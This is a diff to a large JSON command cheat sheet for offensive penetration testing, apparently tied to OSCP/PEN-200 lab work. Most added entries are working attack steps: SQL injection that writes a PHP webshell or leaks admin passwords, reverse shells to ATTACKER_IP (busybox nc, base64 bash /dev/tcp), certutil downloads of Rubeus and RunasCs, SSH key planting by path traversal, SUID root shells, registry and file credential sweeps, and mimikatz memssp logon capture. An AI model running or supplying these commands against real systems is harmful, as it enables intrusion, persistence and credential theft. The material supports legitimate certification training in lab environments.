@@ -7403,6 +7403,11 @@
     "cmd": "' UNION SELECT null,'<?php system($_GET[\"cmd\"]); ?>',null INTO OUTFILE '/var/www/html/shell.php'-- -",
     "explanation": "MySQL: write webshell to disk via INTO OUTFILE",
     "note": "INTO OUTFILE needs FILE privilege, a secure_file_priv that allows the directory, and the web root to be writable by the database user; it also refuses to overwrite an existing file."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Errors are shown on the page: make the error carry the data. In the login field: ' or 1=1 in (select @@version) -- // then ' or 1=1 in (SELECT password FROM users WHERE username = 'admin') -- // - the value comes back inside the error message (PEN-200 10.2.1)."
    }
   ],
   "conditional": {
@@ -7784,6 +7789,11 @@
     "cmd": "%0awhoami",
     "explanation": "Newline injection (URL-encoded) — bypasses some filters",
     "note": "The %0a form is already URL-encoded, so it belongs in a URL or form value and must not be encoded again."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Windows target and the injection works: find out which shell runs it. Send this URL-encoded: (dir 2>&1 *`|echo CMD);&<# rem #>echo PowerShell - the reply says CMD or PowerShell, which decides the reverse shell you send (PEN-200 9.4)."
    }
   ],
   "conditional": {
@@ -7903,6 +7913,14 @@
     "cmd": "exiftool -Comment='<?php system($_GET[\"cmd\"]); ?>' image.jpg -o shell.php.jpg",
     "explanation": "Inject PHP into image EXIF metadata",
     "note": "Needs exiftool and an image to start from. The EXIF comment only runs if the resulting file is parsed as PHP, so it pairs with a double extension or an .htaccess, not on its own."
+   },
+   {
+    "cmd": "ssh-keygen -t rsa -f fileup -N '' && cat fileup.pub > authorized_keys",
+    "explanation": "The upload refuses executable files but lets you set the filename: upload authorized_keys with the filename changed in Burp to ../../../../../../../root/.ssh/authorized_keys (or /home/<user>/.ssh/), then log in with the key (PEN-200 9.3.2)."
+   },
+   {
+    "cmd": "ssh -i fileup -o StrictHostKeyChecking=no root@$IP",
+    "explanation": "Log in with the key you planted. Permission denied means the write did not land in that user's .ssh - try each username from /etc/passwd."
    }
   ],
   "conditional": {
@@ -8681,6 +8699,10 @@
     "cmd": "curl -X PUT http://$IP/api/v1/users/1 -H 'Content-Type: application/json' -d '{\"role\":\"admin\"}'",
     "explanation": "Privilege escalation via API — try changing your role/permissions",
     "note": "This writes. Mass-assignment tests change application state, so keep them inside your scope and note what you changed for the report."
+   },
+   {
+    "cmd": "printf '{GOBUSTER}/v1\\n{GOBUSTER}/v2\\n' > pattern && gobuster dir -u <PROTO>://$IP:<PORT> -w /usr/share/wordlists/dirb/big.txt -p pattern",
+    "explanation": "The course method for API paths: every word is tried as /word/v1 and /word/v2. A 405 means the endpoint exists and wants another verb - try PUT and POST. Then register with an extra \"admin\":\"True\" field and use the token it returns."
    }
   ],
   "conditional": {
@@ -12206,6 +12228,16 @@
     "explanation": "Build a Windows EXE payload to drop and execute",
     "note": "Pairs with the plain nc listener above, not with multi/handler. An unmodified msfvenom EXE is heavily signatured and will often be deleted on write.",
     "env": "kali"
+   },
+   {
+    "cmd": "busybox nc ATTACKER_IP 443 -e sh",
+    "explanation": "The target's nc has no -e and there is no bash: busybox often ships its own nc that does.",
+    "env": "linux"
+   },
+   {
+    "cmd": "echo -n 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' | base64 -w0",
+    "explanation": "The injection breaks on quotes, spaces or special characters: encode the shell on Kali, then send echo${IFS}BASE64|base64${IFS}-d|bash with your output in place of BASE64. ${IFS} stands in for a space.",
+    "env": "kali"
    }
   ],
   "seeAlso": null
@@ -12950,6 +12982,11 @@
     "cmd": "nxc ssh $ALL_IPS -u users_local.txt -p passwords_local.txt --continue-on-success",
     "explanation": "Fallback: plain nxc if nxc_plus is missing or errors. SSH only",
     "env": "kali"
+   },
+   {
+    "cmd": "find /home /var/www -maxdepth 3 -type f 2>/dev/null | grep -viE '\\.(png|jpg|gif|css|js|svg|woff2?)$' | head -100",
+    "explanation": "List what sits in the home directories and web roots, then read the database config files (db.php, config.php, wp-config.php, .env) for passwords and try each one with su.",
+    "env": "linux"
    }
   ],
   "expected": "local.txt prints a 32-character hash. The history and config greps print lines with passwords or connection strings, or nothing. find prints paths of readable key and credential files.",
@@ -13100,6 +13137,11 @@
     "cmd": "grep -rn 'password' /opt/ /srv/ /var/www/ 2>/dev/null | head -30",
     "explanation": "A narrower recursive grep for the literal word password in the three application directories",
     "note": "Case-sensitive and matches one word only, so it misses Password, PASSWD and api_key. The broad grep covers those."
+   },
+   {
+    "cmd": "sudo tcpdump -i lo -A 2>/dev/null | grep -i pass",
+    "explanation": "Only when sudo -l allows tcpdump: sniff the loopback interface for a local service logging in with a cleartext password (PEN-200 18.2.2).",
+    "env": "linux"
    }
   ],
   "seeAlso": null
@@ -13509,6 +13551,11 @@
     "cmd": "find / -perm -4000 ! -path '/usr/lib/*' ! -path '/snap/*' -type f 2>/dev/null",
     "explanation": "The same sweep with two noisy path trees dropped, which shortens the list on a desktop-flavoured install",
     "note": "The exclusions are a convenience, not a safe filter - a planted binary under /usr/lib or /snap would be hidden by this. Run the unfiltered version too."
+   },
+   {
+    "cmd": "find . -exec /bin/bash -p \\; -quit",
+    "explanation": "find itself is SUID: -p keeps the effective root UID, so this is a root shell. The same idea works for any SUID binary GTFOBins lists with a shell escape.",
+    "env": "linux"
    }
   ],
   "seeAlso": null
@@ -13714,6 +13761,11 @@
    {
     "cmd": "grep -r 'CRON' /var/log/ 2>/dev/null | tail -20",
     "explanation": "The same idea across every readable file in /var/log, for distributions that log cron elsewhere or rotate syslog away"
+   },
+   {
+    "cmd": "grep CRON /var/log/syslog 2>/dev/null | tail -30",
+    "explanation": "What cron actually ran and as whom, including jobs in other users' crontabs you cannot read. A (root) CMD line with a script you can write is the lead.",
+    "env": "linux"
    }
   ],
   "seeAlso": null
@@ -14348,6 +14400,11 @@
    {
     "cmd": "while true; do ps -eo user,cmd --no-headers | sort -u > /tmp/p2; diff /tmp/p1 /tmp/p2 2>/dev/null | grep '^>'; mv /tmp/p2 /tmp/p1; sleep 1; done",
     "explanation": "No transfer possible at all: a process-diff loop that prints each new command line as it appears. It misses jobs shorter than a second, which pspy would catch"
+   },
+   {
+    "cmd": "watch -n 1 'ls -al /bin/bash'",
+    "explanation": "pspy shows a root job that touches /bin/bash or runs your writable script: watch for the SUID bit (-rwsr-xr-x) to appear, then /bin/bash -p is a root shell (mentor session: Snoops).",
+    "env": "linux"
    }
   ],
   "install": "pspy is not part of Kali. Run the first command once on Kali to put pspy64 and pspy32 in ~/evil, the folder you serve tools from.",
@@ -16100,6 +16157,13 @@
     "cmd": "cmd /c dir /a:d /b C:\\",
     "section": "FILES",
     "explanation": "List top-level directories on C: by name. This row works from cmd and PowerShell."
+   },
+   {
+    "cmd": "powershell -c \"Get-LocalGroupMember Administrators; Get-LocalGroupMember 'Remote Desktop Users'; Get-LocalGroupMember 'Remote Management Users'\"",
+    "section": "USERS",
+    "fallback": true,
+    "useWhen": "you want to know who can log in to this host and how",
+    "explanation": "Members of the local groups that decide access: Administrators, RDP and WinRM. A second account of yours (dave / daveadmin) in Administrators is the next target."
    }
   ],
   "seeAlso": [
@@ -16420,139 +16484,179 @@
   ],
   "alternatives": [
    {
+    "cmd": "powershell -c \"Get-History; type (Get-PSReadlineOption).HistorySavePath\"",
+    "explanation": "Get-History is this session only; the PSReadLine file survives Clear-History and reboots. Read both",
+    "section": "PS HISTORY",
+    "fallback": true,
+    "useWhen": "the history search printed nothing, or you want transcripts and script-block logs too"
+   },
+   {
+    "cmd": "type %APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
+    "explanation": "The path spelled out for a cmd shell, where the PowerShell one-liner is not available",
+    "shell": "cmd",
+    "section": "PS HISTORY",
+    "fallback": true
+   },
+   {
+    "cmd": "type C:\\Users\\Public\\Transcripts\\*.txt",
+    "explanation": "PowerShell transcription, if it is on. Script Block Logging leaves the same content in event 4104",
+    "shell": "cmd",
+    "section": "PS HISTORY",
+    "fallback": true
+   },
+   {
+    "cmd": "powershell -c \"Get-WinEvent Microsoft-Windows-PowerShell/Operational | ? Id -eq 4104 | % {$_.Message}\"",
+    "explanation": "Script Block Logging keeps the whole command, decoded, even when the history file was cleared - event 4104 is the one to read",
+    "section": "PS HISTORY",
+    "fallback": true
+   },
+   {
     "cmd": "cmd /c \"if exist C:\\windows.old\\Windows\\System32\\config\\SAM (echo OK) else (echo MISSING)\"",
     "explanation": "Old SAM backup left behind by a Windows upgrade. If it is there, copy it with the SYSTEM hive and secretsdump it on Kali for a second set of local NTLMs.",
     "section": "WINDOWS.OLD"
    },
    {
-    "cmd": "dir /s /b C:\\Users\\*.txt C:\\Users\\*.ini C:\\Users\\*.xml C:\\Users\\*.config C:\\inetpub\\*.config C:\\*.bak 2>nul | findstr /v \"Microsoft Windows Packages\"",
-    "explanation": "Sweep user directories and web config paths for interesting files, filtering out the obvious system noise",
+    "cmd": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v DefaultPassword",
+    "explanation": "Winlogon autologon DefaultPassword - occasionally cleartext",
     "shell": "cmd",
-    "fallback": true,
-    "useWhen": "the four cleaner primaries above return nothing"
+    "section": "AUTOLOGON"
    },
    {
-    "cmd": "Get-ChildItem C:\\Users,C:\\inetpub -Recurse -Include *.txt,*.ini,*.xml,*.config,*.bak -File -ErrorAction SilentlyContinue | Where-Object FullName -notmatch 'Microsoft|Windows|Packages' | Select-Object -ExpandProperty FullName",
-    "explanation": "Same file sweep in PowerShell - dir /s /b is cmd syntax and fails in evil-winrm",
-    "shell": "ps",
+    "cmd": "reg query HKLM /f password /t REG_SZ /s 2>nul | findstr /i \"password\" & reg query HKCU /f password /t REG_SZ /s 2>nul | findstr /i \"password\"",
+    "explanation": "Search the whole registry (HKLM and HKCU) for \"password\" values - catches autologon, service and app secrets",
+    "shell": "cmd",
+    "section": "AUTOLOGON",
     "fallback": true,
-    "useWhen": "the four cleaner primaries above return nothing"
+    "useWhen": "DefaultPassword is empty: search the registry for other stored passwords"
+   },
+   {
+    "cmd": "reg query HKLM /f password /t REG_SZ /s 2>$null | findstr /i password; reg query HKCU /f password /t REG_SZ /s 2>$null | findstr /i password",
+    "explanation": "reg.exe works in PowerShell; the chain is ; not & and the redirect is 2>$null",
+    "shell": "ps",
+    "section": "AUTOLOGON",
+    "fallback": true
+   },
+   {
+    "cmd": "reg query HKLM /f password /t REG_SZ /s 2>nul | findstr /i password",
+    "explanation": "Search HKLM only for \"password\" values",
+    "shell": "cmd",
+    "section": "AUTOLOGON",
+    "fallback": true
+   },
+   {
+    "cmd": "reg query \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /s",
+    "explanation": "Proxy configuration, which on a corporate build sometimes carries the credential the proxy wants",
+    "shell": "cmd",
+    "section": "AUTOLOGON",
+    "fallback": true
+   },
+   {
+    "cmd": "dir /s /b C:\\*.kdbx C:\\*.ppk C:\\*.rdp C:\\*.config C:\\*.ini 2>nul",
+    "explanation": "Hunt for KeePass databases, PuTTY keys, RDP files and configs across C:\\",
+    "shell": "cmd",
+    "section": "VAULTS & KEYS"
+   },
+   {
+    "cmd": "dir /s /b C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Credentials\\* 2>nul",
+    "explanation": "Locate DPAPI credential blob files - decrypt them via the DPAPI card",
+    "shell": "cmd",
+    "section": "VAULTS & KEYS",
+    "fallback": true,
+    "useWhen": "no KeePass database, key or RDP file turned up"
+   },
+   {
+    "cmd": "Get-ChildItem C:\\Users\\Public -Recurse -Include *.vbs,*.ps1,*.bat,*.cmd -ErrorAction SilentlyContinue",
+    "explanation": "Scripts left somewhere world-readable, and the ones scheduled tasks call. Hard-coded passwords live here",
+    "shell": "ps",
+    "section": "SCRIPTS & CONFIG"
+   },
+   {
+    "cmd": "type C:\\Users\\Public\\Scripts\\*.* ; Get-ChildItem C:\\Users\\Public -Recurse -Include *.vbs,*.ps1,*.bat",
+    "explanation": "Scripts left in a world-readable place, and the ones scheduled tasks call. Hard-coded passwords live here",
+    "shell": "ps",
+    "section": "SCRIPTS & CONFIG",
+    "fallback": true,
+    "useWhen": "the Public scripts search printed nothing: widen to app storage, unattend files and every profile"
+   },
+   {
+    "cmd": "Get-ChildItem C:\\Users\\<USER>\\AppData\\Local -Include *.db,*.sqlite,*.json,*.config -File -Recurse -ErrorAction SilentlyContinue",
+    "explanation": "Application local storage. Note-taking apps, mail and chat clients keep session files and SQLite databases with credentials in them",
+    "shell": "ps",
+    "section": "SCRIPTS & CONFIG",
+    "fallback": true
    },
    {
     "cmd": "type C:\\unattend.xml 2>nul & type C:\\Windows\\Panther\\Unattend.xml 2>nul & type C:\\Windows\\Panther\\unattend\\Unattend.xml 2>nul",
     "explanation": "Check every unattend.xml location - these can carry a base64-encoded local admin password",
     "shell": "cmd",
     "fallback": true,
-    "useWhen": "the four cleaner primaries above return nothing"
+    "section": "SCRIPTS & CONFIG"
    },
    {
     "cmd": "Get-Content C:\\unattend.xml,C:\\Windows\\Panther\\Unattend.xml,C:\\Windows\\Panther\\unattend\\Unattend.xml -ErrorAction SilentlyContinue | Select-String -Pattern 'Password|Username' -Context 0,1",
     "explanation": "Unattend files, PowerShell form - type with & chaining is cmd only",
     "shell": "ps",
     "fallback": true,
-    "useWhen": "the four cleaner primaries above return nothing"
-   },
-   {
-    "cmd": "reg query HKLM /f password /t REG_SZ /s 2>nul | findstr /i \"password\" & reg query HKCU /f password /t REG_SZ /s 2>nul | findstr /i \"password\"",
-    "explanation": "Search the whole registry (HKLM and HKCU) for \"password\" values - catches autologon, service and app secrets",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "reg query HKLM /f password /t REG_SZ /s 2>$null | findstr /i password; reg query HKCU /f password /t REG_SZ /s 2>$null | findstr /i password",
-    "explanation": "reg.exe works in PowerShell; the chain is ; not & and the redirect is 2>$null",
-    "shell": "ps"
-   },
-   {
-    "cmd": "reg query \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /s",
-    "explanation": "Proxy configuration, which on a corporate build sometimes carries the credential the proxy wants",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "powershell -c \"Get-WinEvent Microsoft-Windows-PowerShell/Operational | ? Id -eq 4104 | % {$_.Message}\"",
-    "explanation": "Script Block Logging keeps the whole command, decoded, even when the history file was cleared - event 4104 is the one to read"
-   },
-   {
-    "cmd": "powershell -c \"Get-History; type (Get-PSReadlineOption).HistorySavePath\"",
-    "explanation": "Get-History is this session only; the PSReadLine file survives Clear-History and reboots. Read both"
-   },
-   {
-    "cmd": "type %APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
-    "explanation": "The path spelled out for a cmd shell, where the PowerShell one-liner is not available",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "Get-ChildItem C:\\Users\\<USER>\\AppData\\Local -Include *.db,*.sqlite,*.json,*.config -File -Recurse -ErrorAction SilentlyContinue",
-    "explanation": "Application local storage. Note-taking apps, mail and chat clients keep session files and SQLite databases with credentials in them",
-    "shell": "ps"
-   },
-   {
-    "cmd": "Get-ChildItem C:\\Users\\Public -Recurse -Include *.vbs,*.ps1,*.bat,*.cmd -ErrorAction SilentlyContinue",
-    "explanation": "Scripts left somewhere world-readable, and the ones scheduled tasks call. Hard-coded passwords live here",
-    "shell": "ps"
-   },
-   {
-    "cmd": "type C:\\Users\\Public\\Scripts\\*.* ; Get-ChildItem C:\\Users\\Public -Recurse -Include *.vbs,*.ps1,*.bat",
-    "explanation": "Scripts left in a world-readable place, and the ones scheduled tasks call. Hard-coded passwords live here",
-    "shell": "ps"
-   },
-   {
-    "cmd": "Get-ChildItem -Path C:\\Users\\ -Include *.txt,*.pdf,*.xls,*.xlsx,*.doc,*.docx -File -Recurse -ErrorAction SilentlyContinue",
-    "explanation": "The document sweep across every profile - the course path for credentials written down rather than stored",
-    "shell": "ps"
-   },
-   {
-    "cmd": "type C:\\Users\\Public\\Transcripts\\*.txt",
-    "explanation": "PowerShell transcription, if it is on. Script Block Logging leaves the same content in event 4104",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v DefaultPassword",
-    "explanation": "Winlogon autologon DefaultPassword - occasionally cleartext",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "cmdkey /list",
-    "explanation": "List stored credentials - pair a hit with runas /savecred",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "runas /savecred /user:admin cmd.exe",
-    "explanation": "Use a stored credential to spawn a shell as that user without knowing its password",
-    "shell": "cmd"
+    "section": "SCRIPTS & CONFIG"
    },
    {
     "cmd": "findstr /si password *.xml *.ini *.txt *.config *.cfg",
     "explanation": "Recursive findstr for \"password\" across common config/text extensions in the current directory",
-    "shell": "cmd"
+    "shell": "cmd",
+    "section": "SCRIPTS & CONFIG",
+    "fallback": true
    },
    {
-    "cmd": "dir /s /b C:\\*.kdbx C:\\*.ppk C:\\*.rdp C:\\*.config C:\\*.ini 2>nul",
-    "explanation": "Hunt for KeePass databases, PuTTY keys, RDP files and configs across C:\\",
-    "shell": "cmd"
+    "cmd": "dir /s /b C:\\Users\\*.txt C:\\Users\\*.ini C:\\Users\\*.xml C:\\Users\\*.config C:\\inetpub\\*.config C:\\*.bak 2>nul | findstr /v \"Microsoft Windows Packages\"",
+    "explanation": "Sweep user directories and web config paths for interesting files, filtering out the obvious system noise",
+    "shell": "cmd",
+    "fallback": true,
+    "section": "SCRIPTS & CONFIG"
    },
    {
-    "cmd": "reg query HKLM /f password /t REG_SZ /s 2>nul | findstr /i password",
-    "explanation": "Search HKLM only for \"password\" values",
-    "shell": "cmd"
+    "cmd": "Get-ChildItem C:\\Users,C:\\inetpub -Recurse -Include *.txt,*.ini,*.xml,*.config,*.bak -File -ErrorAction SilentlyContinue | Where-Object FullName -notmatch 'Microsoft|Windows|Packages' | Select-Object -ExpandProperty FullName",
+    "explanation": "Same file sweep in PowerShell - dir /s /b is cmd syntax and fails in evil-winrm",
+    "shell": "ps",
+    "fallback": true,
+    "section": "SCRIPTS & CONFIG"
    },
    {
-    "cmd": "dir /s /b C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Credentials\\* 2>nul",
-    "explanation": "Locate DPAPI credential blob files - decrypt them via the DPAPI card",
-    "shell": "cmd"
+    "cmd": "Get-ChildItem -Path C:\\Users\\ -Include *.txt,*.pdf,*.xls,*.xlsx,*.doc,*.docx -File -Recurse -ErrorAction SilentlyContinue",
+    "explanation": "The document sweep across every profile - the course path for credentials written down rather than stored",
+    "shell": "ps",
+    "section": "SCRIPTS & CONFIG",
+    "fallback": true
    },
    {
     "cmd": "cmd /c \"for /R C:\\Users %i in (*) do @if not exist %i\\ echo %i\" | findstr /v /i AppData",
-    "explanation": "Every FILE under ANY profile you can read - your own first: planted privesc tools often sit in the foothold user's home (on OSCP C, admintool.exe was in C:\\Users\\<foothold user>), not just Desktop/Documents. The if-not-exist %i\\ test prints files only; findstr /v AppData drops shortcut/cache noise. ANY odd file in a profile is almost always there on purpose - read it. Interactive cmd uses %i; in a .bat double it to %%i."
+    "explanation": "Every FILE under ANY profile you can read - your own first: planted privesc tools often sit in the foothold user's home (on OSCP C, admintool.exe was in C:\\Users\\<foothold user>), not just Desktop/Documents. The if-not-exist %i\\ test prints files only; findstr /v AppData drops shortcut/cache noise. ANY odd file in a profile is almost always there on purpose - read it. Interactive cmd uses %i; in a .bat double it to %%i.",
+    "section": "SCRIPTS & CONFIG",
+    "fallback": true
    },
    {
     "cmd": "Get-ChildItem C:\\Users -Recurse -File -Force -ErrorAction SilentlyContinue | Where-Object FullName -notmatch 'AppData' | Select-Object -ExpandProperty FullName",
-    "explanation": "PowerShell twin for evil-winrm (the for /R form is cmd-only). Walks every profile under C:\\Users; -Force shows hidden; Where-Object ... -notmatch AppData cuts the shortcut noise so a planted exe (e.g. admintool.exe) stands out. Check your OWN profile and Administrator's."
+    "explanation": "PowerShell twin for evil-winrm (the for /R form is cmd-only). Walks every profile under C:\\Users; -Force shows hidden; Where-Object ... -notmatch AppData cuts the shortcut noise so a planted exe (e.g. admintool.exe) stands out. Check your OWN profile and Administrator's.",
+    "section": "SCRIPTS & CONFIG",
+    "fallback": true
+   },
+   {
+    "cmd": "cmdkey /list",
+    "explanation": "List stored credentials - pair a hit with runas /savecred",
+    "shell": "cmd",
+    "section": "SCRIPTS & CONFIG",
+    "fallback": true
    },
    {
     "cmd": "strings -n 6 suspect.exe | grep -iE 'pass|pwd|user|admin|login|secret|key|token'",
     "section": "IN A BINARY",
     "env": "kali",
     "explanation": "Found a custom/odd binary in a profile (e.g. an admintool.exe)? Pull it to Kali (impacket-smbserver, or certutil/iwr over HTTP) and run strings - a hardcoded credential sits in plaintext, usually right beside the \"Enter password\" prompt or the username. On the OSCP, strings is nearly always enough binary analysis; only reach for rabin2 -z / radare2 if the secret looks computed, not literal. Tip: rabin2 -i suspect.exe | grep -i logon - CreateProcessWithLogonW means the tool runs your command as that account, so the recovered password is the real account cred (works with --local-auth)."
+   },
+   {
+    "cmd": "runas /savecred /user:admin cmd.exe",
+    "explanation": "Use a stored credential to spawn a shell as that user without knowing its password",
+    "shell": "cmd",
+    "section": "USE THE PASSWORD"
    },
    {
     "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/RunasCs.exe %TEMP%\\rc.exe\"",
@@ -16569,7 +16673,9 @@
     "cmd": "cd $env:TEMP; .\\rc.exe \"<USER>\" \"<PASS>\" cmd.exe -r \"ATTACKER_IP:443\"",
     "section": "USE THE PASSWORD",
     "shell": "powershell",
-    "explanation": "The same from PowerShell or evil-winrm."
+    "explanation": "The same from PowerShell or evil-winrm.",
+    "fallback": true,
+    "useWhen": "your shell is PowerShell or evil-winrm"
    }
   ],
   "seeAlso": null,
@@ -17247,6 +17353,16 @@
     "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\"",
     "explanation": "mimikatz on the target: dump in-memory creds directly",
     "note": "privilege::debug works from an elevated admin cmd (not only SYSTEM); very commonly caught by AV."
+   },
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"misc::memssp\" \"exit\"",
+    "explanation": "sekurlsa::logonpasswords shows local hashes but no domain ones: Credential Guard is hiding them. This logs the cleartext of every logon from now on to C:\\Windows\\System32\\mimilsa.log - wait for a user or service to log on, then read the file (PEN-200 16.3.5).",
+    "env": "windows"
+   },
+   {
+    "cmd": "type C:\\Windows\\System32\\mimilsa.log",
+    "explanation": "Read the captured logons after memssp has been loaded.",
+    "env": "windows"
    }
   ],
   "conditional": {
@@ -17588,11 +17704,6 @@
     "section": "RUN"
    },
    {
-    "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"SeImpersonate\\\" /c:\\\"SeBackup\\\" /c:\\\"SeRestore\\\" /c:\\\"AlwaysInstallElevated\\\" /c:\\\"Unquoted\\\" /c:\\\"Modifiable\\\" /c:\\\"password\\\" /c:\\\"cmdkey\\\"\"",
-    "explanation": "Quick grep for the leads on the box before pulling the file back",
-    "section": "READ"
-   },
-   {
     "cmd": "download C:/Users/<USER>/AppData/Local/Temp/wp.txt wp.txt",
     "explanation": "Path = what FOLDER printed, forward slashes (backslashes break evil-winrm). Lands in the folder you launched evil-winrm from",
     "section": "READ",
@@ -17623,11 +17734,17 @@
     "section": "READ"
    },
    {
-    "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"SeImpersonate\\\" /c:\\\"SeAssignPrimary\\\" /c:\\\"SeBackup\\\" /c:\\\"SeRestore\\\" /c:\\\"SeDebug\\\" /c:\\\"SeLoadDriver\\\"\"",
-    "explanation": "Token privileges first - the fastest wins. SeImpersonate / SeAssignPrimary -> Potatoes. SeBackup / SeRestore -> SeBackup exploitation. SeDebug -> LSASS. SeLoadDriver -> driver card",
+    "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"SeImpersonate\\\" /c:\\\"SeBackup\\\" /c:\\\"SeRestore\\\" /c:\\\"AlwaysInstallElevated\\\" /c:\\\"Unquoted\\\" /c:\\\"Modifiable\\\" /c:\\\"password\\\" /c:\\\"cmdkey\\\"\"",
+    "explanation": "Quick grep for the leads on the box before pulling the file back",
     "section": "READ",
     "fallback": true,
     "useWhen": "you want the raw findstr instead of peasread"
+   },
+   {
+    "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"SeImpersonate\\\" /c:\\\"SeAssignPrimary\\\" /c:\\\"SeBackup\\\" /c:\\\"SeRestore\\\" /c:\\\"SeDebug\\\" /c:\\\"SeLoadDriver\\\"\"",
+    "explanation": "Token privileges first - the fastest wins. SeImpersonate / SeAssignPrimary -> Potatoes. SeBackup / SeRestore -> SeBackup exploitation. SeDebug -> LSASS. SeLoadDriver -> driver card",
+    "section": "READ",
+    "fallback": true
    },
    {
     "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"AlwaysInstallElevated\\\" /c:\\\"Unquoted\\\" /c:\\\"Modifiable Services\\\" /c:\\\"File Permissions\\\"\"",
@@ -24082,6 +24199,11 @@
     "cmd": "impacket-GetNPUsers domain.local/user:password -dc-ip $DC_IP -request",
     "explanation": "The credentialed version: it enumerates candidate accounts from the directory instead of from your list",
     "note": "Use this in place of the users.txt run once you hold any domain credential - it covers accounts your name list never guessed."
+   },
+   {
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/Rubeus.exe %TEMP%\\rb.exe && %TEMP%\\rb.exe asreproast /nowrap\"",
+    "explanation": "From a domain-joined Windows foothold with no credential on Kali: pull Rubeus from ~/evil (python3 -m http.server 8081) and roast in one step. Copy the hash to Kali and crack it with hashcat -m 18200.",
+    "env": "windows"
    }
   ],
   "priority": 6,
@@ -24498,6 +24620,21 @@
     "cmd": "python3 targetedKerberoast.py -d domain.local -u compromised -p password --dc-ip $DC_IP",
     "explanation": "GenericWrite on a user: write an SPN onto the account, Kerberoast it, then delete the SPN again. Use this when you must not change the target's password",
     "note": "targetedKerberoast.py is not installed. Only worth it if the account's password is human-chosen and crackable; a long or random password makes the hash useless."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "AllExtendedRights on a user includes the right to reset its password: treat it as ForceChangePassword and use the net rpc password line. On a computer object it can read the LAPS password.",
+    "links": [
+     [
+      "v3-adx-11",
+      "ForceChangePassword abuse"
+     ],
+     [
+      "v3-ad-15b",
+      "LAPS password reading"
+     ]
+    ]
    }
   ],
   "conditional": {
@@ -25200,6 +25337,11 @@
    {
     "cmd": "powershell -c \"[System.Activator]::CreateInstance([type]::GetTypeFromProgID('MMC20.Application.1','<HOST>')).Document.ActiveView.ExecuteShellCommand('cmd',$null,'/c <CMD>','7')\"",
     "explanation": "DCOM through MMC20. The quietest of the three and the one that survives when the others are blocked",
+    "env": "windows"
+   },
+   {
+    "cmd": "powershell -c \"$c=New-Object System.Management.Automation.PSCredential('<DOMAIN>\\<USER>',(ConvertTo-SecureString '<PASS>' -AsPlainText -Force)); Enter-PSSession -ComputerName <HOST> -Credential $c\"",
+    "explanation": "Native WinRM from a Windows foothold (admin or Remote Management Users on the target). Use the hostname, and needs an interactive PowerShell such as RDP - it does not nest inside evil-winrm.",
     "env": "windows"
    }
   ],
